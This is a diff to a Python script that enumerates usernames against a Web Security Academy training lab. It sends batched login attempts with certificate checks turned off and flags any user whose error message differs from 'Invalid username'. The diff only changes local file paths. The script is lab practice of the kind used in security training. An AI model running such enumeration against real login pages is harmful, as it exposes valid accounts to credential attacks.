@@ -1,7 +1,7 @@
 import urllib.request, ssl, re, http.cookiejar, urllib.parse, json, sys
 ctx = ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
 url = 'https://0a6f0052049513ca81605cba006900e4.web-security-academy.net/'
-lists = json.load(open(r'C:/Users/akunp/.cursor/projects/empty-window/trenches-playbook-bot/data/authtest_lists.json'))
+lists = json.load(open(r'D:/bots/trenches-playbook-bot/data/authtest_lists.json'))
 users = lists['users']
 start = int(sys.argv[1]); batch = int(sys.argv[2])
 cj = http.cookiejar.CookieJar()
@@ -19,5 +19,5 @@ for u in users[start:start+batch]:
     results.append((u, msg))
     if msg != 'Invalid username':
         print("DIFF:", u, "→", msg)
-json.dump(results, open(r'C:/Users/akunp/.cursor/projects/empty-window/trenches-playbook-bot/data/authenum_msg_' + str(start) + '.json', 'w'))
+json.dump(results, open(r'D:/bots/trenches-playbook-bot/data/authenum_msg_' + str(start) + '.json', 'w'))
 print("done", start)
